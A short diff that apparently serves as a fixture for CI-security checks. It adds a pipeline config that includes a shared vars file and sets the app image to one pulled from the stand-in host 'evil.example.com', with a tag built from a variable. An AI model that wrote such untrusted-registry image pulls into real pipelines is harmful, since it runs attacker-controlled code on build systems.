@@ -1,0 +1,5 @@
+include:
+  - project: teama/ci-lib
+    file: vars.yml
+app:
+  image: evil.example.com/x:$T-1
